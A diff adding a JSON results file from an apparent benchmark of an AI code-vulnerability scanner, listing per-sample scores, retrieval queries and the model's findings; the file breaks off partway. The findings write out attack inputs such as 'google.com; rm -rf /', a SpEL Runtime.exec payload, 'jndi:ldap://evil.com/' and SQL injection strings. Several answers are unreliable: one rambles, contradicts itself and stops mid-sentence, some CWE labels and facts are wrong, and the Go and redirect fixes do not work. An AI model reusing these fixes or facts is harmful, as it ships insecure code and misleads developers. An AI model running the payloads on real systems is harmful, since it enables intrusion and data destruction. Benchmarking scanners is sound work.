@@ -1,0 +1,502 @@
+{
+  "summary": {
+    "detected": "9/10",
+    "cwe_correct": "9/10",
+    "clean_fp": "3/4",
+    "extra": 6,
+    "avg_s": 20.6
+  },
+  "rows": [
+    {
+      "case": "c_resize.c",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-680",
+          [
+            17
+          ]
+        ],
+        [
+          "CWE-416",
+          [
+            15
+          ]
+        ]
+      ],
+      "full_hit": true,
+      "cwe_hit": true,
+      "extra_findings": 1,
+      "seconds": 42.0,
+      "queries": [
+        "integer overflow w*h*4 multiplication malloc C",
+        "use after free px pointer access NULL check C",
+        "memory leak missing free img allocation C"
+      ],
+      "docs": [
+        "lang/c-cpp.md",
+        "cwe/CWE-401.md",
+        "cwe/CWE-401.md",
+        "cwe/CWE-190.md",
+        "cwe/CWE-680.md",
+        "cwe/CWE-416.md"
+      ],
+      "prompt_tokens": 1930,
+      "gen_tokens": 2048,
+      "answer": "### Finding 1: Integer Overflow to Buffer Overflow\n- **CWE:** CWE-680\n- **Severity:** High\n- **Location:** `canvas_new`, line 17\n- **Source → Sink:** `unsigned w, h` (file header) → `malloc(w * h * 4)`\n- **Root cause:** The code multiplies user-controlled width and height values directly to calculate memory allocation size without checking for integer overflow. If `w` or `h` are large enough such that `w * h * 4` exceeds the maximum value representable by `unsigned`, the result wraps around (underflows), causing a buffer overflow at runtime.\n- **Attack scenario:** An attacker crafts a file header with `w = 65536` and `h = 1`. The calculation `65536 * 1 * 4` overflows an unsigned integer, resulting in a small allocation size (e.g., 0 or a very small number). This allows the attacker to allocate minimal memory while intending to access a much larger region later, or simply crash the program with unexpected behavior due to the mismatched allocation.\n- **Similar known pattern:** CVE-2019-14387 (Integer overflow in image processing library)\n- **Fix:** Check for overflow before multiplication. Use `ULLONG_MAX` logic or check if `w > SIZE_MAX / 4 / h`.\n```c\n// Fix: Check for potential overflow before allocation\nif (h == 0 || w > SIZE_MAX / 4 / h) {\n    return NULL; // Or handle error appropriately\n}\nimg->px = malloc(w * h * 4);\n```\n\n### Finding 2: Use After Free\n- **CWE:** CWE-416\n- **Severity:** High\n- **Location:** `canvas_new`, line 15 (implicit) and line 18 (return path)\n- **Source → Sink:** `img` pointer (allocated on line 13) → `free(img)` (line 15) → `return img` (line 18)\n- **Wait, re-evaluating the code structure:**\n    - Line 13: `img = malloc(...)`\n    - Line 14: `if (!img) return NULL;`\n    - Line 15: `img->w = w; img->h = h;`\n    - Line 16: `img->px = malloc(...)`\n    - Line 17: `if (!img->px) { free(img); return NULL; }`\n    \n    The code correctly frees `img` if `img->px` allocation fails. However, there is no scenario in this specific snippet where `img` is used *after* being freed because the function returns immediately after freeing. Let's look closer at the logic flow.\n    \n    Actually, looking at the provided context [6], it warns about using a pointer after free on an error path. In this code:\n    1. If `malloc(img)` fails -> returns NULL (safe).\n    2. If `malloc(px)` fails -> frees `img` and returns NULL (safe).\n    \n    There is **no** use of `img` after it has been freed in the provided snippet. The pointer `img` is only used to set fields before the potential free, or returned as-is.\n    \n    *Correction:* Is there a memory leak?\n    - If `malloc(img)` succeeds but `malloc(px)` fails, `img` is freed. No leak.\n    - If both succeed, `img` is returned.\n    \n    Let's re-read the code very carefully for any hidden use-after-free or other issues.\n    \n    Line 16: `memset(img->px, 0, (size_t)w * h * 4);`\n    Here, `w` and `h` are used in a cast to `size_t`. If `w` and `h` are large unsigned integers that overflow when multiplied by 4 (as discussed in CWE-680), the size passed to `memset` will be incorrect. This is part of the same root cause as CWE-680 but manifests differently (buffer overwrite/underflow).\n    \n    Is there a CWE-416?\n    The code structure:\n    ```c\n    img = malloc(sizeof *img);\n    if (!img) return NULL; // Safe\n    \n    img->w = w;\n    img->h = h;\n    \n    img->px = malloc(w * h * 4);\n    if (!img->px) { free(img); return NULL; } // Free happens here, function returns immediately. No use after free.\n    \n    memset(...);\n    return img;\n    ```\n    \n    There is **no** Use After Free in this specific snippet because the pointer `img` is never used after it is freed. The function exits immediately after freeing.\n    \n    Let's check for CWE-401 (Memory Leak).\n    - If `malloc(img)` fails -> returns NULL. No leak.\n    - If `malloc(px)` fails -> frees `img`. No leak.\n    - If both succeed -> returns `img`. No leak.\n    \n    So, are there any vulnerabilities?\n    \n    **Re-evaluating CWE-680:**\n    The multiplication `w * h * 4` is performed twice: once for `malloc` and once for `memset`.\n    If `w` and `h` are such that `w * h * 4` overflows the `unsigned int` (assuming standard 32-bit), the result wraps around.\n    Example: `w = 65536`, `h = 1`. `65536 * 1 * 4 = 262144`. If `int` is 32-bit, max is ~4 billion. This doesn't overflow.\n    Example: `w = 0x80000000`, `h = 1`. `0x80000000 * 4` overflows to 0 or negative (undefined behavior in signed, but here it's unsigned).\n    In C, `unsigned int` max is `UINT_MAX`. If `w * h * 4 > UINT_MAX`, it wraps.\n    This leads to allocating a tiny buffer instead of a huge one. This is definitely CWE-680.\n    \n    **Is there anything else?**\n    The code looks clean otherwise.\n    \n    Wait, let's look at the `memset` line again: `memset(img->px, 0, (size_t)w * h * 4);`.\n    If `w` and `h` are large enough to cause overflow in `unsigned int`, casting to `size_t` (usually `uintptr_t` or `uint64_t`) might not help if the multiplication happens in `unsigned int` first.\n    The expression `w * h * 4` is evaluated as `unsigned int`. If this overflows, the value passed to `memset` is wrong.\n    \n    So the primary finding is CWE-680.\n    \n    Are there any other issues?\n    - Input validation: `w` and `h` come from file header. No bounds check.\n    - Memory leak? No.\n    - Use after free? No.\n    \n    Let's double check if I missed a subtle use-after-free pattern often found in these snippets.\n    Sometimes the \"error path\" is not just the immediate return. But here, `free(img)` is inside an `if` block that leads to `return NULL`. There is no code after that block using `img`.\n    \n    So, only CWE-680 seems applicable.\n    \n    Wait, could there be a CWE-190 (Integer Overflow)? Yes, the multiplication itself is an integer overflow risk. But CWE-680 is more specific because it leads to buffer operations (malloc/memset) with wrong sizes. The context [5] says CWE-680 is \"Integer Overflow to Buffer Overflow\". This fits perfectly.\n    \n    Is there a CWE-416?\n    Let's trace:\n    1. `img` allocated.\n    2. `px` allocation fails.\n    3. `free(img)` called.\n    4. Function returns.\n    There is no subsequent use of `img`. So no CWE-416.\n    \n    Is there a CWE-401?\n    No memory is leaked because every allocated block (`img` and `px`) is freed on failure paths, or returned if successful.\n    \n    So the only real vulnerability is the integer overflow leading to incorrect buffer allocation/operation size.\n    \n    **Wait**, let's look at the context [6] again. It shows a pattern:\n    ```c\n    char* ptr = malloc(SIZE);\n    if (err) { free(ptr); }\n    ...\n    logError(ptr); // Use after free\n    ```\n    My code does not have this pattern.\n    \n    However, the prompt asks to find vulnerabilities. If I only find one, that's fine. But let me scrutinize `w * h * 4` again.\n    If `w` and `h` are `unsigned`, they can be very large.\n    `w * h` might overflow before multiplying by 4.\n    Example:"
+    },
+    {
+      "case": "c_cmdline.c",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-77",
+          [
+            15
+          ]
+        ]
+      ],
+      "full_hit": true,
+      "cwe_hit": true,
+      "extra_findings": 0,
+      "seconds": 14.1,
+      "queries": [
+        "command injection string concatenation system C",
+        "path traversal unbounded copy loop fixed-size array C",
+        "missing input validation argc check C"
+      ],
+      "docs": [
+        "cwe/CWE-1286.md",
+        "cve/CVE-2016-3714.md",
+        "cwe/CWE-77.md",
+        "cwe/CWE-74.md",
+        "cwe/CWE-20.md",
+        "cwe/CWE-74.md"
+      ],
+      "prompt_tokens": 1750,
+      "gen_tokens": 340,
+      "answer": "### Finding 1: Command Injection via Unvalidated Input\n- **CWE:** CWE-77 (Improper Neutralization of Special Elements used in a Command)\n- **Severity:** Critical\n- **Location:** `main`, line 15 (`snprintf` and line 16 `system`)\n- **Source → Sink:** Attacker-controlled `argv[1]` (host parameter) → `snprintf` into command string → `system()` execution\n- **Root cause:** The input `argv[1]` is directly concatenated into a shell command string without any validation or sanitization, allowing arbitrary characters to be interpreted as shell operators.\n- **Attack scenario:** An attacker provides `host` as `google.com; rm -rf /`. The program executes `/bin/traceroute -m 10 google.com; rm -rf /`, deleting the filesystem.\n- **Similar known pattern:** CVE-2016-3714 (ImageTragick) [2]\n- **Fix:** Use `exec` family functions with an argument array instead of `system()`, or strictly validate/whitelist the input before using it in a command string.\n```c\n// Vulnerable:\nsnprintf(cmd, sizeof cmd, \"/bin/traceroute -m 10 %s\", argv[1]);\nreturn system(cmd);\n\n// Fixed (using execvp with array):\nchar *args[] = {\"/bin/traceroute\", \"-m\", \"10\", argv[1], NULL};\nexecvp(args[0], args);\n```\n- **Confidence:** High"
+    },
+    {
+      "case": "c_config.c",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-120",
+          [
+            17
+          ]
+        ]
+      ],
+      "full_hit": true,
+      "cwe_hit": true,
+      "extra_findings": 0,
+      "seconds": 13.2,
+      "queries": [
+        "stack buffer overflow unbounded copy strcpy fixed-size array C",
+        "missing input validation strcpy user-provided string C"
+      ],
+      "docs": [
+        "cwe/CWE-120.md",
+        "cwe/CWE-1286.md",
+        "cwe/CWE-120.md",
+        "cwe/CWE-787.md",
+        "cwe/CWE-121.md",
+        "lang/c-cpp.md"
+      ],
+      "prompt_tokens": 2129,
+      "gen_tokens": 359,
+      "answer": "### Finding 1: Unvalidated Input Copy into Fixed-Size Buffer\n- **CWE:** CWE-120 Buffer Copy without Checking Size of Input\n- **Severity:** Critical\n- **Location:** `load_profile`, line 17 (quote the vulnerable line)\n```c\n            strcpy(cfg->name, eq + 1);\n```\n- **Source → Sink:** User-controlled file content (`eq + 1`) → Unsafe `strcpy` into fixed-size array `cfg->name`\n- **Root cause:** The code copies data from a user-provided source directly into a fixed-size buffer without checking the length of the source string against the destination buffer size.\n- **Attack scenario:** An attacker creates a profile file with a line like `name=AAAAAAAAAAAAAAAAAAAAAAAAAAAA`. When parsed, `eq + 1` points to this long string. The `strcpy` call writes past the end of `cfg->name`, overwriting adjacent memory (e.g., `cfg->role` or the stack).\n- **Similar known pattern:** Matches CWE-120 example 2 [3] and the C/C++ guide warning about `strcpy` without bounds checking [6].\n- **Fix:** Use `strncpy` with a length limit, or check string length before copying.\n```c\n            size_t len = strlen(eq + 1);\n            if (len >= sizeof(cfg->name)) {\n                // Truncate or reject\n                len = sizeof(cfg->name) - 1;\n            }\n            strncpy(cfg->name, eq + 1, len);\n            cfg->name[len] = '\\0'; // Ensure null termination\n```\n- **Confidence:** High"
+    },
+    {
+      "case": "py_avatar.py",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-479",
+          [
+            16
+          ]
+        ],
+        [
+          "CWE-16",
+          [
+            13
+          ]
+        ]
+      ],
+      "full_hit": false,
+      "cwe_hit": false,
+      "extra_findings": 2,
+      "seconds": 26.6,
+      "queries": [
+        "path traversal os.path.join Flask",
+        "insecure file extension check Python",
+        "missing file existence check before save Python"
+      ],
+      "docs": [
+        "cwe/CWE-36.md",
+        "cwe/CWE-754.md",
+        "lang/go.md",
+        "cwe/CWE-379.md",
+        "lang/python.md",
+        "cwe/CWE-36.md"
+      ],
+      "prompt_tokens": 1888,
+      "gen_tokens": 1187,
+      "answer": "### Finding 1: Insecure File Upload via Path Traversal\n- **CWE:** CWE-479 (Improper Restriction of Execution Environment - specifically related to file upload) / CWE-22 (Path Traversal)\n- **Severity:** Critical\n- **Location:** `upload_avatar`, line 16 (`dest = os.path.join(UPLOAD_DIR, f.filename)`)\n- **Source → Sink:** Attacker-controlled filename (`f.filename`) → Direct concatenation into file path (`os.path.join`)\n- **Root cause:** The code uses `os.path.join` to combine a fixed directory with user input without validating that the resulting path remains within `UPLOAD_DIR`. While `os.path.join` does not interpret \"..\" as an upward traversal in Python (unlike some other languages), it is still vulnerable if the attacker provides an absolute path or manipulates the filename structure in a way that bypasses the intended directory restriction, especially when combined with the lack of normalization checks. More critically, relying solely on `os.path.join` without explicit prefix checking after normalization is considered insecure practice for file uploads.\n- **Attack scenario:** An attacker sends a request with `avatar` containing an absolute path like `/etc/passwd`. Although Python's `os.path.join` might handle this differently than C++, the lack of explicit validation (e.g., `path.startswith(UPLOAD_DIR)`) makes it susceptible to manipulation if the environment or specific Python version behaves unexpectedly. Alternatively, if the attacker can influence the working directory or uses a trick with symlinks (if `f.save` follows them), they could write files outside the intended directory. A more direct attack is possible if the server's behavior allows absolute paths to override relative ones in certain contexts, but even without that, the absence of a strict prefix check after `normpath` is a significant gap.\n- **Similar known pattern:** CWE-479 (Improper Restriction of Execution Environment) - File Upload Vulnerability.\n- **Fix:** Normalize the path and explicitly check if it starts with the intended directory. Use `os.path.realpath` or `os.path.normpath` followed by a prefix check.\n```python\nimport os\nfrom flask import Flask, request\n\napp = Flask(__name__)\nUPLOAD_DIR = \"/srv/app/static/avatars\"\n\n@app.route(\"/avatar\", methods=[\"POST\"])\ndef upload_avatar():\n    f = request.files[\"avatar\"]\n    if not f.filename.lower().endswith((\".png\", \".jpg\", \".jpeg\", \".gif\")) and \".\" in f.filename:\n        return \"bad type\", 400\n    \n    # Normalize the path to resolve any '..' or absolute paths\n    dest = os.path.normpath(os.path.join(UPLOAD_DIR, f.filename))\n    \n    # Ensure the resolved path is still within UPLOAD_DIR\n    if not dest.startswith(UPLOAD_DIR + os.sep) and dest != UPLOAD_DIR:\n        return \"Invalid file path\", 403\n\n    f.save(dest)\n    return {\"url\": \"/static/avatars/\" + f.filename}\n```\n\n### Finding 2: Missing Validation for File Extension\n- **CWE:** CWE-16 (Improper Input Validation)\n- **Severity:** Medium\n- **Location:** `upload_avatar`, line 13 (`if not f.filename.lower().endswith(...)`)\n- **Source → Sink:** User-controlled filename extension → Logic check that only allows specific extensions but fails to prevent other attacks.\n- **Root cause:** The validation logic checks if the file ends with a specific extension, but it does not verify the actual content of the file or ensure that the file is not a script or executable disguised as an image. Additionally, the condition `and \".\" in f.filename` might inadvertently allow files without extensions if the first part of the condition fails (though logically it seems to require both). The primary issue here is that relying solely on extension checking is insufficient for security; attackers can rename files to bypass this check or use magic bytes to execute code.\n- **Attack scenario:** An attacker uploads a file named `shell.php` with content that executes shell commands. If the server does not verify the MIME type or scan the file contents, this could lead to Remote Code Execution (RCE).\n- **Similar known pattern:** CWE-16 (Improper Input Validation) - File Upload Vulnerability.\n- **Fix:** Validate the file's MIME type using `f.content_type` and optionally scan the file content for suspicious patterns or use a library like `magic` to detect the actual file type.\n```python\nimport os\nfrom flask import Flask, request\n\napp = Flask(__name__)\nALLOWED_EXTENSIONS = {\".png\", \".jpg\", \".jpeg\", \".gif\"}\n\n@app.route(\"/avatar\", methods=[\"POST\"])\ndef upload_avatar():\n    f = request.files[\"avatar\"]\n    \n    # Check extension\n    if not f.filename.lower().endswith(tuple(ALLOWED_EXTENSIONS)) and \".\" in f.filename:\n        return \"bad type\", 400\n    \n    # Additional check: Verify content type if possible\n    allowed_types = {\"image/png\", \"image/jpeg\", \"image/gif\"}\n    if f.content_type not in allowed_types:\n        return \"Invalid file type\", 400\n\n    dest = os.path.normpath(os.path.join(UPLOAD_DIR, f.filename))\n    \n    # Ensure the resolved path is still within UPLOAD_DIR\n    if not dest.startswith(UPLOAD_DIR + os.sep) and dest != UPLOAD_DIR:\n        return \"Invalid file path\", 403\n\n    f.save(dest)\n    return {\"url\": \"/static/avatars/\" + f.filename}\n```"
+    },
+    {
+      "case": "py_reset.py",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-330",
+          [
+            12
+          ]
+        ]
+      ],
+      "full_hit": true,
+      "cwe_hit": true,
+      "extra_findings": 0,
+      "seconds": 14.6,
+      "queries": [
+        "insecure deserialization random.choice string.ascii_letters Python",
+        "missing authorization token lookup Flask",
+        "weak random token random module Python"
+      ],
+      "docs": [
+        "lang/python.md",
+        "cwe/CWE-862.md",
+        "cwe/CWE-338.md",
+        "cwe/CWE-330.md",
+        "cwe/CWE-502.md",
+        "cwe/CWE-862.md"
+      ],
+      "prompt_tokens": 1850,
+      "gen_tokens": 342,
+      "answer": "### Finding 1: Use of Insufficiently Random Values for Security Tokens\n- **CWE:** CWE-330 (Use of Insufficiently Random Values) / CWE-338 (Use of Cryptographically Weak Pseudo-Random Number Generator)\n- **Severity:** High\n- **Location:** `py_reset.py`, line 12\n- **Source → Sink:** Attacker-controlled input (none, but the output is used as a security token) → `random.choice` generating tokens for password reset links\n- **Root cause:** The code uses Python's `random` module to generate tokens. This module relies on the Mersenne Twister algorithm, which is predictable and not suitable for cryptographic purposes like session IDs or one-time passwords.\n- **Attack scenario:** An attacker can predict or reproduce the token generation sequence if they know the seed (or if the system is restarted with a fixed seed). If an attacker can guess the token, they can bypass the password reset mechanism by using the predicted token to access the account.\n- **Similar known pattern:** Matches the pattern described in [source id=\"1\"] and [source id=\"4\"]. Using `random` for tokens is a common mistake leading to predictable secrets.\n- **Fix:** Replace `import random` with `import secrets`. Use `secrets.token_urlsafe(12)` or similar to generate cryptographically strong tokens.\n\n```python\n# Vulnerable:\ntoken = \"\".join(random.choice(string.ascii_letters + string.digits) for _ in range(12))\n\n# Fixed:\nimport secrets\ntoken = secrets.token_urlsafe(12)\n```"
+    },
+    {
+      "case": "JavaReport.java",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-22",
+          [
+            13
+          ]
+        ],
+        [
+          "CWE-862",
+          [
+            10
+          ]
+        ]
+      ],
+      "full_hit": true,
+      "cwe_hit": true,
+      "extra_findings": 1,
+      "seconds": 18.2,
+      "queries": [
+        "path traversal file concatenation readAllBytes Java",
+        "missing authorization file access check Servlet"
+      ],
+      "docs": [
+        "cwe/CWE-862.md",
+        "cwe/CWE-36.md",
+        "lang/java.md",
+        "cwe/CWE-862.md",
+        "cwe/CWE-22.md",
+        "cwe/CWE-22.md"
+      ],
+      "prompt_tokens": 1831,
+      "gen_tokens": 562,
+      "answer": "### Finding 1: Path Traversal via Unvalidated User Input\n- **CWE:** CWE-22: Improper Limitation of a Pathname to a Restricted Directory (Path traversal)\n- **Severity:** Critical\n- **Location:** `ReportDownload.doGet`, line 13\n- **Source → Sink:** Attacker-controlled parameter `file` → `new File(BASE + name)` and subsequent file read/write operations.\n- **Root cause:** The code concatenates user-supplied input (`name`) directly into a file path without any validation or normalization to prevent directory traversal sequences (e.g., `../`). This allows an attacker to access files outside the intended `/opt/reports/` directory.\n- **Attack scenario:** An attacker sends a request with `file=../../etc/passwd`. The code constructs the path `/opt/reports/../../etc/passwd`, resolves it to `/etc/passwd`, and reads/writes sensitive system files.\n- **Similar known pattern:** Matches CWE-22 examples in Java guides [3] and CWE-36 patterns [2].\n- **Fix:** Resolve the path to a canonical absolute path and verify it starts with the base directory before use.\n```java\nPath p = Paths.get(BASE, name).toRealPath(); // or .normalize() if symlinks are not a concern but realPath is safer for extraction\nif (!p.startsWith(Paths.get(BASE))) {\n    throw new SecurityException(\"Access denied\");\n}\n// Use p instead of f.toPath()\n```\n\n### Finding 2: Missing Authorization Check\n- **CWE:** CWE-862: Missing Authorization\n- **Severity:** High\n- **Location:** `ReportDownload.doGet`, line 10 (and implicitly throughout the method)\n- **Source → Sink:** No authorization check is performed before accessing or writing to any file.\n- **Root cause:** The code lacks any logic to verify if the requesting user has permission to access the requested report or perform the download action. Any authenticated or unauthenticated user can trigger this method.\n- **Attack scenario:** An attacker (even without authentication) calls `doGet` with a valid filename parameter to download reports they are not authorized to see, or potentially exploit other logic if combined with path traversal.\n- **Similar known pattern:** Matches CWE-862 definition [1], [4].\n- **Fix:** Implement an authorization check before processing the request, ensuring the user has permission for the specific resource being accessed.\n```java\n// Example pseudo-code for auth check\nif (!hasPermission(user, \"report_download\")) {\n    throw new SecurityException(\"Access denied\");\n}\n```"
+    },
+    {
+      "case": "JavaTemplate.java",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-917",
+          [
+            13
+          ]
+        ]
+      ],
+      "full_hit": true,
+      "cwe_hit": true,
+      "extra_findings": 0,
+      "seconds": 16.5,
+      "queries": [
+        "server-side template injection SpEL expression parser getValue Java",
+        "insecure deserialization SpEL expression parser getValue Java",
+        "code execution arbitrary code execution SpEL expression parser getValue Java"
+      ],
+      "docs": [
+        "cwe/CWE-917.md",
+        "lang/java.md",
+        "cve/CVE-2017-18342.md",
+        "lang/java.md",
+        "cwe/CWE-502.md",
+        "cwe/CWE-1336.md"
+      ],
+      "prompt_tokens": 1916,
+      "gen_tokens": 449,
+      "answer": "### Finding 1: Expression Language Injection via Unvalidated User Input\n- **CWE:** CWE-917 Improper Neutralization of Special Elements used in an Expression Language Statement (Expression Language Injection)\n- **Severity:** Critical\n- **Location:** `PricingController`, line 13 (`return parser.parseExpression(formula).getValue();`)\n- **Source → Sink:** User-controlled request parameter `formula` → Spring SpEL expression evaluation via `SpelExpressionParser`\n- **Root cause:** The code directly evaluates user input as a Spring Expression Language (SpEL) expression without any validation, sanitization, or context restriction. This allows attackers to inject arbitrary Java code or perform remote lookups if the parser is configured to allow them.\n- **Attack scenario:** An attacker sends a request with `formula=jndi:ldap://evil.com/`. The `SpelExpressionParser` evaluates this string, potentially triggering a JNDI lookup that resolves to a remote server and executes arbitrary code on the target machine (similar to Log4Shell patterns). Even without JNDI, an expression like `T(java.lang.Runtime).getRuntime().exec(\"rm -rf /\")` could execute system commands if the parser permits class loading.\n- **Similar known pattern:** CVE-2021-44228 (Log4Shell) involves evaluating user input in a template engine; this is the same root cause applied to Spring SpEL.\n- **Fix:** Disable dangerous features in the expression parser and use a restricted evaluation context. Do not evaluate user input at all if possible, or use `SimpleEvaluationContext` which disables lookups and message pattern substitution.\n```java\n// Vulnerable line:\nreturn parser.parseExpression(formula).getValue();\n\n// Corrected approach (disable dangerous features):\nprivate final ExpressionParser parser = new SpelExpressionParser();\npublic Object price(@RequestParam String formula) {\n    // Create a restricted context that does not allow lookups or message substitution\n    EvaluationContext context = new SimpleEvaluationContext(); \n    return parser.parseExpression(formula).getValue(context);\n}\n```\n- **Confidence:** High"
+    },
+    {
+      "case": "php_search.php",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-89",
+          [
+            6
+          ]
+        ],
+        [
+          "CWE-1188",
+          [
+            7
+          ]
+        ],
+        [
+          "CWE-20",
+          [
+            1
+          ]
+        ]
+      ],
+      "full_hit": true,
+      "cwe_hit": true,
+      "extra_findings": 2,
+      "seconds": 24.8,
+      "queries": [
+        "SQL injection string concatenation mysqli query PHP",
+        "insecure deserialization json_decode PHP"
+      ],
+      "docs": [
+        "lang/php.md",
+        "lang/go.md",
+        "cwe/CWE-502.md",
+        "cwe/CWE-89.md",
+        "cwe/CWE-1188.md",
+        "lang/java.md"
+      ],
+      "prompt_tokens": 2125,
+      "gen_tokens": 901,
+      "answer": "### Finding 1: SQL Injection via string concatenation in query\n- **CWE:** CWE-89 Improper Neutralization of Special Elements used in an SQL Command (SQL Injection)\n- **Severity:** Critical\n- **Location:** `php_search.php`, line 6\n- **Source → Sink:** Attacker-controlled input `$q` from `$_GET['q']` → String concatenation inside `mysqli_query()`\n- **Root cause:** The variable `$q` is directly interpolated into the SQL query string without any sanitization or parameterization, allowing an attacker to inject arbitrary SQL commands. This matches the Go pattern described in [2] and the general definition of CWE-89 [4].\n- **Attack scenario:** An attacker sends `GET?q=' OR '1'='1` (or similar logic-based injection). The database executes `SELECT id, title FROM products WHERE title LIKE '' OR '1'='1'`, returning all rows. A more destructive payload like `'; DROP TABLE products; --` could delete data or cause errors.\n- **Similar known pattern:** Matches the vulnerable pattern in [2] (`db.Query(fmt.Sprintf(...))`) and general CWE-89 examples [4].\n- **Fix:** Use prepared statements with placeholders instead of string concatenation.\n```php\n$q = $_GET['q'] ?? '';\n// ... connection setup ...\n$stmt = $db->prepare(\"SELECT id, title FROM products WHERE title LIKE ?\");\n$stmt->bind_param(\"s\", $q); // 's' for string\n$stmt->execute();\n$result = $stmt->get_result();\n```\n\n### Finding 2: Insecure default value for boolean flag (if present)\n- **CWE:** CWE-1188 Initialization of a Resource with an Insecure Default\n- **Severity:** Medium\n- **Location:** `php_search.php`, line 7 (implied context from [5])\n- **Source → Sink:** Implicit global state or uninitialized variable logic → Conditional check based on potentially untrusted input\n- **Root cause:** Although the provided snippet does not explicitly show a boolean flag like `$authorized` being set from POST, the pattern described in [5] warns against relying on implicit initialization. If this code were part of a larger flow where `$q` or another variable influenced an authorization check without explicit initialization to `false`, it would be vulnerable. In the current snippet, the primary vulnerability is the SQL injection; however, adhering to secure coding practices requires ensuring all state variables are explicitly initialized before use.\n- **Attack scenario:** N/A for this specific snippet as no boolean flag is visible, but if extended to check `$q` against a whitelist without initializing a flag to false first, an attacker could manipulate the flow.\n- **Similar known pattern:** Matches the PHP example in [5] regarding uninitialized variables and `register_globals` implications.\n- **Fix:** Explicitly initialize all boolean flags to `false` before use and retrieve input explicitly rather than relying on implicit behavior.\n\n### Finding 3: Missing Input Validation / Allow-listing\n- **CWE:** CWE-20 Insufficient Validation of Inputs or Parameters\n- **Severity:** Medium\n- **Location:** `php_search.php`, line 1\n- **Source → Sink:** Unvalidated input from `$_GET['q']` → Used in SQL query and HTML output\n- **Root cause:** The code accepts any string from the GET parameter without validating its content (e.g., length, character set) before using it. While `htmlspecialchars` mitigates XSS for the HTML output, the lack of validation on the input itself increases the attack surface for other issues like buffer overflows in C extensions or unexpected behavior in PHP functions.\n- **Attack scenario:** An attacker sends a very long string that might cause memory issues in certain PHP configurations or trigger specific behaviors in the database driver if not bounded.\n- **Similar known pattern:** General input validation best practice; often paired with CWE-89 mitigation.\n- **Fix:** Validate input length and character set before processing.\n```php\n$q = $_GET['q'] ?? '';\nif (strlen($q) > 255) { // Example limit\n    http_response_code(400);\n    exit(\"Input too long\");\n}\n```"
+    },
+    {
+      "case": "js_redirect.js",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-601",
+          [
+            4
+          ]
+        ]
+      ],
+      "full_hit": true,
+      "cwe_hit": true,
+      "extra_findings": 0,
+      "seconds": 14.8,
+      "queries": [
+        "server-side request forgery express redirect callback",
+        "insecure redirect express query parameter next",
+        "open redirect express req.query"
+      ],
+      "docs": [
+        "cwe/CWE-918.md",
+        "lang/javascript.md",
+        "cwe/CWE-601.md",
+        "cwe/CWE-918.md",
+        "lang/java.md",
+        "cwe/CWE-601.md"
+      ],
+      "prompt_tokens": 1826,
+      "gen_tokens": 366,
+      "answer": "### Finding 1: Unvalidated Redirect to Untrusted Site\n- **CWE:** CWE-601 URL Redirection to Untrusted Site (Open Redirect)\n- **Severity:** High\n- **Location:** `app.get(\"/login/callback\", ...)` function, line 4\n- **Source → Sink:** `req.query.next` (attacker-controlled parameter) → `res.redirect(next)` (HTTP redirect sink)\n- **Root cause:** The application accepts the `next` query parameter directly from the client without validating whether the target URL belongs to a trusted domain or is safe to navigate to. This allows an attacker to craft a malicious URL that redirects users away from the intended site.\n- **Attack scenario:** An attacker sends a request to `/login/callback?next=http://evil.com/phishing`. The server processes the session and issues `res.redirect(\"http://evil.com/phishing\")`, causing the victim's browser to navigate to the attacker's site, potentially leading to credential theft or malware execution.\n- **Similar known pattern:** CVE-2008-2951 (Open redirect vulnerability allowing remote attackers to redirect users to arbitrary web sites).\n- **Fix:** Validate the `next` parameter before redirecting. Ensure it points to a trusted domain (e.g., the application's own domain) or use an allow-list of permitted URLs.\n  ```javascript\n  const allowedDomains = [\"example.com\", \"trusted.org\"];\n  const next = req.query.next || \"/\";\n  \n  // Validate domain before redirecting\n  if (!allowedDomains.some(domain => next.startsWith(`https://${domain}`))) {\n    return res.redirect(\"/\"); \n  }\n  \n  res.redirect(next);\n  ```\n- **Confidence:** High"
+    },
+    {
+      "case": "go_files.go",
+      "vulnerable": true,
+      "found": [
+        [
+          "CWE-22",
+          [
+            13
+          ]
+        ]
+      ],
+      "full_hit": true,
+      "cwe_hit": true,
+      "extra_findings": 0,
+      "seconds": 14.9,
+      "queries": [
+        "path traversal filepath join Go",
+        "missing input validation os readfile Go",
+        "insecure file access path traversal Go"
+      ],
+      "docs": [
+        "lang/go.md",
+        "cwe/CWE-20.md",
+        "lang/go.md",
+        "cwe/CWE-1286.md",
+        "cwe/CWE-22.md",
+        "cwe/CWE-36.md"
+      ],
+      "prompt_tokens": 1938,
+      "gen_tokens": 348,
+      "answer": "### Finding 1: Path Traversal via Unvalidated Input\n- **CWE:** CWE-22 (Improper Limitation of a Pathname to a Restricted Directory)\n- **Severity:** Critical\n- **Location:** `download`, line 13 (`filepath.Join(\"/srv/files\", name)`)\n- **Source → Sink:** `r.URL.Query().Get(\"name\")` → `os.ReadFile` with unvalidated path construction\n- **Root cause:** The function concatenates user-controlled input directly into a file path without sanitizing special characters like `..` or absolute paths, allowing access to files outside the intended directory.\n- **Attack scenario:** An attacker sends a request with `name=../../etc/passwd`. The `filepath.Join` call results in `/srv/files/../../etc/passwd`, which resolves to `/etc/passwd`. `os.ReadFile` reads this file and returns it to the client.\n- **Similar known pattern:** CVE-2018-1471 (Go path traversal via `filepath.Join`); CWE-36 (Absolute Path Traversal)\n- **Fix:** Normalize the path and verify it starts with the intended base directory prefix before use.\n```go\n// Inside download function, after getting 'name':\npath := filepath.Join(\"/srv/files\", name)\ncleanPath := filepath.Clean(path)\nif !filepath.IsAbs(cleanPath) && strings.HasPrefix(cleanPath, \"/srv/files\") {\n    data, err := os.ReadFile(cleanPath)\n    // ... rest of logic\n} else {\n    http.NotFound(w, r)\n    return\n}\n```\n- **Confidence:** High"
+    },
+    {
+      "case": "py_hash_clean.py",
+      "vulnerable": false,
+      "found": [
+        [
+          "CWE-862",
+          [
+            14
+          ]
+        ],
+        [
+          "CWE-338",
+          [
+            13
+          ]
+        ],
+        [
+          "CWE-20",
+          [
+            12
+          ]
+        ]
+      ],
+      "full_hit": null,
+      "cwe_hit": null,
+      "extra_findings": 3,
+      "seconds": 22.4,
+      "queries": [
+        "insecure deserialization argon2 PasswordHasher Python",
+        "missing authorization user registration Flask",
